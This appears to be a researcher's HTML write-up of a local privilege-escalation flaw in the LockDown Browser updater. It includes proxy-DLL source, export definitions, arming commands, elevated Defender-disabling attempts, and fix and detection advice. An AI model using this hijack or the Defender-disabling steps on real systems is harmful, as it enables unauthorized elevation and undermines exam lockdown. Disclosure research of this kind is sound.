@@ -1,0 +1,477 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="description" content="a DLL search-order hijack in the Respondus LockDown Browser updater">
+    <link rel="stylesheet" href="../style.css">
+    <title>Check for updates, get code execution - redecorate</title>
+    <style>
+        .back-link {
+            display: inline-block;
+            margin-bottom: 30px;
+            color: #a6adc8;
+            text-decoration: none;
+            font-size: 0.9rem;
+        }
+        .back-link:hover { color: #f5c2e7; text-decoration: underline; }
+
+        .writeup-header { text-align: left; border-bottom: 1px solid #313244; padding-bottom: 30px; margin-bottom: 40px; }
+        .writeup-title { font-size: 2rem; font-weight: 400; margin-bottom: 12px; color: #cdd6f4; line-height: 1.2; }
+        .writeup-subtitle { font-size: 0.98rem; color: #a6adc8; margin: 0 0 18px; line-height: 1.6; }
+        .writeup-meta { display: flex; gap: 16px; flex-wrap: wrap; font-size: 0.9rem; color: #7f849c; align-items: center; }
+        .meta-item { display: flex; align-items: center; gap: 8px; }
+        .tag { display: inline-block; padding: 2px 8px; border: 1px solid #45475a; border-radius: 999px; color: #a6adc8; background: #181825; font-size: 0.85rem; }
+
+        .lang-icons { display: inline-flex; align-items: center; gap: 10px; }
+        .lang-icon { width: 20px; height: 20px; vertical-align: middle; }
+
+        nav.toc { background: #181825; border: 1px solid #45475a; border-radius: 4px; padding: 20px; margin: 30px 0; }
+        nav.toc h3 { color: #cdd6f4; margin-bottom: 12px; font-size: 1.1rem; }
+        nav.toc ul { list-style: none; padding: 0; margin: 0; }
+        nav.toc li { margin-bottom: 8px; }
+        nav.toc a { color: #a6adc8; text-decoration: none; font-size: 0.95rem; }
+        nav.toc a:hover { color: #f5c2e7; text-decoration: underline; }
+
+        .writeup-content h2 { font-size: 1.4rem; font-weight: 500; margin: 40px 0 16px; color: #cdd6f4; padding-bottom: 8px; border-bottom: 1px solid #313244; }
+        .writeup-content h3 { font-size: 1.1rem; font-weight: 500; margin: 26px 0 12px; color: #cdd6f4; }
+        .writeup-content h4 { font-size: 1rem; font-weight: 500; margin: 20px 0 10px; color: #cdd6f4; }
+        .writeup-content p { margin-bottom: 16px; color: #bac2de; line-height: 1.7; }
+        .writeup-content li { color: #bac2de; line-height: 1.6; margin-bottom: 6px; }
+        .writeup-content strong { color: #cdd6f4; }
+        .writeup-content code:not(pre code) { background: #181825; border: 1px solid #45475a; border-radius: 4px; padding: 1px 5px; color: #cdd6f4; }
+
+        .writeup-figure { margin: 28px 0 0; }
+        .writeup-figure img { display: block; width: 100%; height: auto; border: 1px solid #45475a; border-radius: 6px; }
+        .writeup-figure figcaption { margin-top: 10px; color: #7f849c; font-size: 0.85rem; line-height: 1.5; }
+
+        .code-block { background: #181825; border: 1px solid #45475a; border-radius: 6px; margin: 16px 0; overflow: hidden; }
+        .code-header { display: flex; align-items: center; gap: 8px; padding: 10px 12px; background: #313244; border-bottom: 1px solid #45475a; color: #a6adc8; font-size: 0.9rem; font-family: 'SF Mono', Monaco, 'Cascadia Code', 'Roboto Mono', Consolas, 'Courier New', monospace; }
+        .code-block pre { margin: 0; padding: 16px; overflow-x: auto; color: #cdd6f4; }
+        .code-block code { font-family: 'SF Mono', Monaco, 'Cascadia Code', 'Roboto Mono', Consolas, 'Courier New', monospace; }
+
+        .note { border-left: 3px solid #89b4fa; background: #181825; padding: 14px 16px; margin: 20px 0; color: #bac2de; }
+        .note strong { color: #cdd6f4; }
+        .note.warning { border-left-color: #fab387; }
+
+        .table-wrap { overflow-x: auto; margin: 16px 0; }
+        .data-table { width: 100%; border-collapse: collapse; font-size: 0.82rem; line-height: 1.45; }
+        .data-table th, .data-table td { border: 1px solid #45475a; padding: 7px 9px; vertical-align: top; text-align: left; }
+        .data-table th { background: #313244; color: #cdd6f4; font-weight: 500; }
+        .data-table td { color: #bac2de; }
+        .data-table code { background: transparent; border: none; padding: 0; color: #cdd6f4; }
+
+        .writeup-footer { margin-top: 50px; padding-top: 30px; border-top: 1px solid #313244; text-align: center; }
+        .writeup-footer p { font-size: 0.9rem; color: #7f849c; margin: 0; }
+
+        @media (max-width: 768px) {
+            .writeup-title { font-size: 1.6rem; }
+            .writeup-meta { flex-direction: column; align-items: flex-start; gap: 8px; }
+            .writeup-content h2 { font-size: 1.3rem; }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <main class="main">
+            <header class="writeup-header">
+                <h1 class="writeup-title">Check for updates, get code execution</h1>
+                <p class="writeup-subtitle">a DLL search-order hijack in the Respondus LockDown Browser updater</p>
+                <div class="writeup-meta">
+                    <div class="meta-item">
+                        <span class="lang-icons">
+                            <img src="../images/cpp.svg" class="lang-icon" alt="C++" title="C++"/>
+                            <img src="../images/windows.svg" class="lang-icon" alt="Windows" title="Windows"/>
+                        </span>
+                    </div>
+                    <div class="meta-item"><span class="tag">v2.1.6.02-updater</span></div>
+                </div>
+            </header>
+
+            <div class="note">
+                <strong>note:</strong> local security research on a machine I own. <br>everything here was demonstrated against the installed client, not a third-party system.
+            </div>
+
+            <nav class="toc">
+                <h3>table of contents</h3>
+                <ul>
+                    <li><a href="#section1">1. introduction</a></li>
+                    <li><a href="#section2">2. the update path</a></li>
+                    <li><a href="#section3">3. static analysis</a></li>
+                    <li><a href="#section4">4. the hijack</a></li>
+                    <li><a href="#section5">5. triggering it</a></li>
+                    <li><a href="#section6">6. what the token gets you</a></li>
+                    <li><a href="#section7">7. root cause and fix</a></li>
+                    <li><a href="#section8">8. conclusion</a></li>
+                    <li><a href="#appendix-a">appendix a - observed artifacts</a></li>
+                    <li><a href="#appendix-b">appendix b - proxy exports</a></li>
+                    <li><a href="#appendix-c">appendix c - test log</a></li>
+                </ul>
+            </nav>
+
+            <article class="writeup-content">
+                <section id="section1">
+                    <h2>1. introduction</h2>
+                    <p>
+                        the browser bypass was about the policy layer: a signed browser, a kernel driver, a hook module, and enough user-mode policy checks to fill a small phone book. this is about the other executable that runs during a lockdown session: the updater.
+                    </p>
+                    <p>
+                        LockDown Browser 2.1.6.02 copies <code>LockDownUpdater.exe</code> into <code>%TEMP%</code>, gives the copy a name from <code>GetTempFileNameA</code>, and runs it with the same elevated token as the browser. the copy imports <code>WININET.dll</code>. <code>WININET.dll</code> is not a KnownDLL. the application directory is <code>%TEMP%</code>, so the normal loader search order looks there first.
+                    </p>
+                    <p>
+                        a standard user can write to <code>%TEMP%</code>. that is the whole bug. literally. there is no memory corruption, no race, no kernel exploit. the updater is signed, elevated, and willing to load a DLL from a directory the user controls.
+                    </p>
+                </section>
+
+                <section id="section2">
+                    <h2>2. the update path</h2>
+                    <h3>2.1 the version gate</h3>
+                    <p>
+                        the startup path does not always run the updater. the main executable compares a version field against <code>0x5462</code>, which is decimal <code>21602</code>, or <code>2.1.6.02</code>. if the field is not greater than that, the startup path skips the updater and goes somewhere else. on the installed 2.1.6.02 build, a normal launch is not enough.
+                    </p>
+                    <p>
+                        the updater is still reachable from the update dialog. the dialog procedure at <code>0x140197f70</code> calls the same update function at <code>0x1401d3710</code> from <code>0x140198f7b</code> and <code>0x140199184</code>. the user-facing trigger is the <strong>Get Update</strong> action.
+                    </p>
+
+                    <h3>2.2 the temp copy</h3>
+                    <p>
+                        the update function resolves the installed <code>LockDownUpdater.exe</code> path, gets the user temp directory, and creates a temporary name with the prefix <code>up</code>:
+                    </p>
+                    <div class="table-wrap">
+                        <table class="data-table">
+                            <thead>
+                                <tr><th>call site</th><th>API</th><th>purpose</th></tr>
+                            </thead>
+                            <tbody>
+                                <tr><td><code>0x1401d3797</code></td><td><code>GetModuleFileNameA</code></td><td>resolve the LDB install path</td></tr>
+                                <tr><td><code>0x1401d37f0</code></td><td><code>GetTempPathA</code></td><td>resolve <code>%TEMP%</code></td></tr>
+                                <tr><td><code>0x1401d3818</code></td><td><code>GetTempFileNameA</code></td><td>create <code>%TEMP%\upXXXX.tmp</code></td></tr>
+                                <tr><td><code>0x1401d3850</code></td><td><code>CopyFileA</code></td><td>copy the signed updater into temp</td></tr>
+                                <tr><td><code>0x1401d3a3c</code></td><td><code>CreateProcessA</code></td><td>run the temp copy</td></tr>
+                            </tbody>
+                        </table>
+                    </div>
+                    <p>
+                        the filename that actually appears in the child process is not <code>upXXXX.tmp</code>. it is <code>upXXXX.tmpLockDownUpdater.exe</code>. in the live runs the temp directory contained a zero-byte <code>up2017.tmp</code> and a 242,112-byte <code>up2017.tmpLockDownUpdater.exe</code>. the child's <code>GetModuleFileNameW</code> returned the second path.
+                    </p>
+                    <div class="note">
+                        the zero-byte marker and the real copy use the same prefix. the child image name includes the updater filename appended to the temp name.
+                    </div>
+
+                    <h3>2.3 why the DLL search order matters</h3>
+                    <p>
+                        the updater imports <code>WININET.dll</code>. <code>WININET.dll</code> is not listed under the KnownDLLs registry key on this machine. KnownDLLs are resolved from <code>System32</code> and are not eligible for application-directory redirection. <code>WININET</code> is not one of them.
+                    </p>
+                    <p>
+                        the default loader search order begins with the application directory, which is the directory containing the executable. for the temp updater, that directory is <code>%TEMP%</code>. if <code>%TEMP%\WININET.dll</code> exists, the loader finds it before the system copy. no <code>.local</code> file is required. no manifest trick is required. this is ordinary DLL search order, which is the problem.
+                    </p>
+                </section>
+
+                <section id="section3">
+                    <h2>3. static analysis</h2>
+                    <h3>3.1 the update function</h3>
+                    <p>
+                        <code>FUN_1401d3710</code> is the function that builds the temp copy and launches it. the arguments include the application object and a flag for the update mode. the function uses <code>GetModuleFileNameA</code> and a string append to find <code>LockDownUpdater.exe</code>, then uses the temp APIs above. the command line is built with a format that starts with the quoted temp path and appends the updater arguments.
+                    </p>
+                    <div class="code-block">
+                        <div class="code-header">update flow</div>
+                        <pre><code>GetModuleFileNameA(NULL, path, ...)
+replace the filename with "LockDownUpdater.exe"
+
+GetTempPathA(..., temp)
+GetTempFileNameA(temp, "up", 0, marker)
+
+copy LockDownUpdater.exe to
+    marker + "LockDownUpdater.exe"
+
+CreateProcessA(
+    NULL,
+    "\"&lt;marker&gt;LockDownUpdater.exe\" /wa...",
+    ...)
+</code></pre>
+                    </div>
+
+                    <h3>3.2 no secure DLL search</h3>
+                    <p>
+                        the updater is a normal Win32 executable with a normal import table. there is no secure DLL search policy in effect for the child, and it is launched from the writable temp directory. the loader resolves <code>WININET.dll</code> before the updater's entry point, using the default search order, which placed <code>%TEMP%</code> ahead of <code>System32</code>.
+                    </p>
+                    <p>
+                        this is why a <code>WININET.dll</code> proxy in <code>%TEMP%</code> is enough. the proxy does not need to implement the full WinINET API. it only needs to satisfy the imports and survive long enough for the payload to run.
+                    </p>
+
+                    <h3>3.3 the .local red herring</h3>
+                    <p>
+                        the first attempt tried to cover every possible <code>upXXXX.tmp.local</code> name because the temp path is unpredictable. that created 65,536 empty files. it was unnecessary.
+                    </p>
+                    <p>
+                        the actual child image is <code>upXXXX.tmpLockDownUpdater.exe</code>, which does not match those <code>.local</code> names. the proxy loaded anyway. the loader was not using the <code>.local</code> file. it was using the application directory, which is <code>%TEMP%</code>, and finding <code>WININET.dll</code> there.
+                    </p>
+                    <div class="note warning">
+                        <strong>lesson learned:</strong> if a temp-executed signed binary imports a non-KnownDLL, the application-directory search is already enough.
+                    </div>
+                </section>
+
+                <section id="section4">
+                    <h2>4. the hijack</h2>
+                    <h3>4.1 the proxy</h3>
+                    <p>
+                        the proxy is a DLL named <code>WININET.dll</code>. it exports the six functions the updater imports, starts a worker in <code>DllMain</code>, and waits for the payload to finish before the updater can call a stub and exit.
+                    </p>
+                    <div class="code-block">
+                        <div class="code-header">proxy</div>
+                        <pre><code>static HANDLE g_done;
+
+extern "C" void Stub() {
+    WaitForSingleObject(g_done, 20000);
+    ExitProcess(0);
+}
+
+BOOL DllMain(HMODULE module, DWORD reason, LPVOID) {
+    if (reason == DLL_PROCESS_ATTACH) {
+        DisableThreadLibraryCalls(module);
+        g_done = CreateEventW(nullptr, TRUE, FALSE, nullptr);
+        CreateThread(nullptr, 0, Worker, nullptr, 0, nullptr);
+    }
+    return TRUE;
+}
+</code></pre>
+                    </div>
+                    <p>
+                        the exports are aliases to <code>Stub</code> and are defined in a <code>.def</code> file:
+                    </p>
+                    <div class="code-block">
+                        <div class="code-header">wininet_proxy.def</div>
+                        <pre><code>LIBRARY WININET
+EXPORTS
+    InternetOpenW=Stub
+    InternetCloseHandle=Stub
+    HttpOpenRequestW=Stub
+    HttpSendRequestW=Stub
+    InternetConnectW=Stub
+    InternetReadFile=Stub
+</code></pre>
+                    </div>
+                    <p>
+                        the worker loads a payload by name from the same directory. because the updater's application directory is <code>%TEMP%</code>, <code>LoadLibraryW(L"payload.dll")</code> resolves to <code>%TEMP%\payload.dll</code>. the payload runs in the elevated updater process. the proxy's stubs keep the process alive until the worker is done.
+                    </p>
+
+                    <h3>4.2 running it</h3>
+                    <p>
+                        no administrator prompt is needed to arm the hijack. a standard user can copy two files into <code>%TEMP%</code>:
+                    </p>
+                    <div class="code-block">
+                        <div class="code-header">arm</div>
+                        <pre><code>copy WININET.dll  %TEMP%\WININET.dll
+copy payload.dll  %TEMP%\payload.dll
+</code></pre>
+                    </div>
+                    <p>
+                        the elevated step is LDB's own update check. the user launches LDB, approves LDB's UAC prompt, and presses <strong>Get Update</strong>. the updater copies itself to temp and runs. the proxy loads. the payload starts.
+                    </p>
+                    <p>
+                        the important part is what does <strong>not</strong> happen: our code never asks for administrator. the only elevation is the one LDB already has.
+                    </p>
+                </section>
+
+                <section id="section5">
+                    <h2>5. triggering it</h2>
+                    <p>
+                        the live test used a simple payload that logged its image path, token elevation, integrity level, and SID, then performed a few fun defender calls. the interesting part for this writeup is the load, not the actual payload.
+                    </p>
+                    <div class="code-block">
+                        <div class="code-header">%TEMP%\UpdaterHijack.log</div>
+                        <pre><code>[2026-11-30 05:01:07] [+] WININET proxy loaded into
+    C:\Users\...\Temp\up2017.tmpLockDownUpdater.exe
+[2026-11-30 05:01:07] [+] payload.dll loaded;
+    waiting for its attempt to finish
+</code></pre>
+                    </div>
+                    <div class="code-block">
+                        <div class="code-header">%TEMP%\DefenderDemo.log</div>
+                        <pre><code>[2026-11-30 05:01:08] [+] payload attached to PID 16892
+    image=C:\Users\...\Temp\up2017.tmpLockDownUpdater.exe
+[2026-11-30 05:01:08] [*] token elevated: 1
+[2026-11-30 05:01:08] [*] integrity RID: 0x3000
+</code></pre>
+                    </div>
+                    <p>
+                        the child image path is the proof. it is the signed updater, copied into the user temp directory, running with the browser's elevated token, with an unsigned <code>WININET.dll</code> from the same directory mapped into it.
+                    </p>
+
+                    <h3>5.1 the update gate</h3>
+                    <p>
+                        on 2.1.6.02, the startup check is not enough. the version value is equal to the installed build, so the startup path does not call the updater. the update dialog is simply the trigger. if the user does not have a Get Update action in their build, the startup gate must be satisfied by a server-advertised newer version or the update path must be reached another way. in this build, the dialog path is present and works.
+                    </p>
+                    <p>
+                        the updater itself does not need to complete an update. the proxy loads during process initialization, before the updater decides whether an update is available.
+                    </p>
+                </section>
+
+                <section id="section6">
+                    <h2>6. what the token gets you</h2>
+                    <p>
+                        the updater token is an elevated administrator token with high integrity. the payload can write to protected locations, start processes, modify LDB's files, and do anything else the updater can do.
+                    </p>
+                    <div class="table-wrap">
+                        <table class="data-table">
+                            <thead>
+                                <tr><th>operation</th><th>result from elevated updater</th></tr>
+                            </thead>
+                            <tbody>
+                                <tr><td><code>OpenService(WinDefend, SERVICE_STOP)</code></td><td>access denied (5)</td></tr>
+                                <tr><td><code>OpenProcess(MsMpEng.exe, PROCESS_TERMINATE)</code></td><td>access denied (5)</td></tr>
+                                <tr><td>write <code>Features\TamperProtection</code></td><td>access denied (5) while Tamper Protection is on</td></tr>
+                                <tr><td><code>Set-MpPreference -DisableRealtimeMonitoring $true</code></td><td>returns 0; ignored while Tamper Protection is on</td></tr>
+                                <tr><td>same call with Tamper Protection off</td><td>real-time protection turns off</td></tr>
+                            </tbody>
+                        </table>
+                    </div>
+                    <p>
+                        so the updater gives you elevated code execution, not a Defender bypass. that is still enough to demonstrate the update-path bug, and it is enough to run any payload that only needs the browser's token. the Defender result is a separate boundary and should not be sold as part of this bug.
+                    </p>
+                </section>
+
+                <section id="section7">
+                    <h2>7. root cause and fix</h2>
+                    <h3>7.1 root cause</h3>
+                    <p>
+                        the updater is trusted because it is signed. the copy is placed in a directory the user can write. the loader then resolves a non-KnownDLL from that directory before the system copy. the signature on the executable does not protect the DLL search path.
+                    </p>
+                    <ul>
+                        <li>the update copy is written to <code>%TEMP%</code>, which is user-writable by design;</li>
+                        <li>the executable is launched from that directory, making it the application directory;</li>
+                        <li>the updater imports <code>WININET.dll</code>, which is not a KnownDLL;</li>
+                        <li>the process is created with the browser's elevated token;</li>
+                        <li>there is no secure DLL search policy and no absolute DLL path for the import.</li>
+                    </ul>
+
+                    <h3>7.2 fix</h3>
+                    <p>
+                        the clean fix is to stop treating a user-writable directory as an application directory for an elevated process. in order of preference:
+                    </p>
+                    <ol>
+                        <li>do not copy the updater into <code>%TEMP%</code>. run it from <code>Program Files</code>, or stage it in an administrator-only directory with an explicit ACL.</li>
+                        <li>if a temp copy is unavoidable, create a private directory under <code>%ProgramData%</code> with an ACL that grants write access only to Administrators and SYSTEM, then run the copy from there.</li>
+                        <li>call <code>SetDefaultDllDirectories(LOAD_LIBRARY_SEARCH_SYSTEM32)</code> for the updater, and load any application DLLs with an absolute path or <code>LOAD_LIBRARY_SEARCH_APPLICATION_DIR</code> only after the directory is secured.</li>
+                        <li>verify the Authenticode signature and hash of the copy before executing it, and do not rely on the signature of the original file.</li>
+                        <li>avoid appending a fixed executable name to a user-controlled temp name. use a secure staging directory and a random filename with a restrictive DACL.</li>
+                    </ol>
+                    <p>
+                        blocking <code>.local</code> files would not have fixed this. the working load did not use one.
+                    </p>
+
+                    <h3>7.3 detection</h3>
+                    <p>
+                        the process image path is the high-signal artifact: a signed <code>LockDownUpdater.exe</code> copy named <code>up*.tmpLockDownUpdater.exe</code> running from <code>%TEMP%</code>. image-load telemetry for an unsigned <code>WININET.dll</code> in the same directory is the second. process creation with the updater path followed by a network connection or child process is the third.
+                    </p>
+                    <ul>
+                        <li>Sysmon event 1: process image path under <code>%TEMP%\up*.tmpLockDownUpdater.exe</code>;</li>
+                        <li>Sysmon event 7: image load of <code>WININET.dll</code> from <code>%TEMP%</code> by that process;</li>
+                        <li>Sysmon event 11: creation of <code>%TEMP%\upXXXX.tmpLockDownUpdater.exe</code>;</li>
+                        <li>file write of an unsigned <code>WININET.dll</code> in <code>%TEMP%</code> immediately before the update.</li>
+                    </ul>
+                </section>
+
+                <section id="section8">
+                    <h2>8. conclusion</h2>
+                    <p>
+                        the browser bypass was a fight with the policy layer. the updater is a much smaller bug. a signed, elevated executable that loads a DLL from the user's temp directory.
+                    </p>
+                    <p>
+                        no exploit chain is required. the user puts <code>WININET.dll</code> in <code>%TEMP%</code>, clicks Get Update, and the elevated updater loads it. the only UAC prompt in the chain belongs to LockDown Browser. chances are some school admin allows lockdown browser on the students machines with admin...
+                    </p>
+                    <p>
+                        the fix is not a new signature check on the updater. it is to stop running the updater from a directory the user can write, and to stop resolving non-KnownDLL imports from that directory.
+                    </p>
+                </section>
+
+                <section id="appendix-a">
+                    <h2>appendix a - observed artifacts</h2>
+                    <div class="table-wrap">
+                        <table class="data-table">
+                            <thead>
+                                <tr><th>path</th><th>size</th><th>notes</th></tr>
+                            </thead>
+                            <tbody>
+                                <tr><td><code>%TEMP%\up2017.tmp</code></td><td>0</td><td>zero-byte temp marker created by <code>GetTempFileNameA</code></td></tr>
+                                <tr><td><code>%TEMP%\up2017.tmpLockDownUpdater.exe</code></td><td>242112</td><td>copy of the signed updater; child image path</td></tr>
+                                <tr><td><code>%TEMP%\WININET.dll</code></td><td>173056</td><td>unsigned proxy; exports the six imports as stubs</td></tr>
+                                <tr><td><code>%TEMP%\payload.dll</code></td><td>varies</td><td>code loaded by the proxy inside the updater</td></tr>
+                            </tbody>
+                        </table>
+                    </div>
+                    <p>
+                        the updater copy keeps the original signed PE and the original timestamp. the temp name is the only difference. the zero-byte marker is not the executable.
+                    </p>
+                </section>
+
+                <section id="appendix-b">
+                    <h2>appendix b - proxy exports</h2>
+                    <p>
+                        these are the functions resolved from <code>WININET.dll</code>:
+                    </p>
+                    <div class="table-wrap">
+                        <table class="data-table">
+                            <thead>
+                                <tr><th>export</th><th>proxy behavior</th></tr>
+                            </thead>
+                            <tbody>
+                                <tr><td><code>InternetOpenW</code></td><td>stub</td></tr>
+                                <tr><td><code>InternetCloseHandle</code></td><td>stub</td></tr>
+                                <tr><td><code>HttpOpenRequestW</code></td><td>stub</td></tr>
+                                <tr><td><code>HttpSendRequestW</code></td><td>stub</td></tr>
+                                <tr><td><code>InternetConnectW</code></td><td>stub</td></tr>
+                                <tr><td><code>InternetReadFile</code></td><td>stub</td></tr>
+                            </tbody>
+                        </table>
+                    </div>
+                    <p>
+                        if the proxy is missing an export, the loader fails the updater before <code>DllMain</code> and the payload never runs.
+                </section>
+
+                <section id="appendix-c">
+                    <h2>appendix c - test log</h2>
+                    <div class="code-block">
+                        <div class="code-header">successful updater load</div>
+                        <pre><code>[2026-11-30 05:01:07] [+] WININET proxy loaded in
+    C:\Users\...\Temp\up2017.tmpLockDownUpdater.exe
+[2026-11-30 05:01:07] [+] payload.dll loaded;
+    waiting for its attempt to finish
+[2026-11-30 05:01:08] [+] payload attached to PID 16892
+    image=C:\Users\...\Temp\up2017.tmpLockDownUpdater.exe
+[2026-11-30 05:01:08] [*] token elevated: 1
+[2026-11-30 05:01:08] [*] integrity RID: 0x3000
+</code></pre>
+                    </div>
+                    <div class="code-block">
+                        <div class="code-header">same run, earlier check</div>
+                        <pre><code>[2026-11-30 04:55:20] [+] WININET proxy loaded in
+    C:\Users\...\Temp\upD1A2.tmpLockDownUpdater.exe
+[2026-11-30 04:55:21] [+] DefenderDemo attached to PID 23104
+    image=C:\Users\...\Temp\upD1A2.tmpLockDownUpdater.exe
+[2026-11-30 04:55:21] [*] token elevated: 1
+[2026-11-30 04:55:21] [*] integrity RID: 0x3000
+</code></pre>
+                    </div>
+                </section>
+            </article>
+        </main>
+
+        <footer class="footer">
+            <div class="footer-content">
+                <div class="footer-bottom">
+                    <a href="../" class="back-link">&larr; back to main site</a>
+                    <div class="footer-bottom-inner">
+                        <div class="copyright-line">
+                            <p>&copy; 2026 redecorate.dev</p>
+                            <p>letdown updater writeup - v2.1.6.02-updater</p>
+                        </div>
+                        <p id="footer-quote"></p>
+                    </div>
+                </div>
+            </div>
+        </footer>
+    </div>
+    <script src="../script.js" defer></script>
+</body>
+</html>
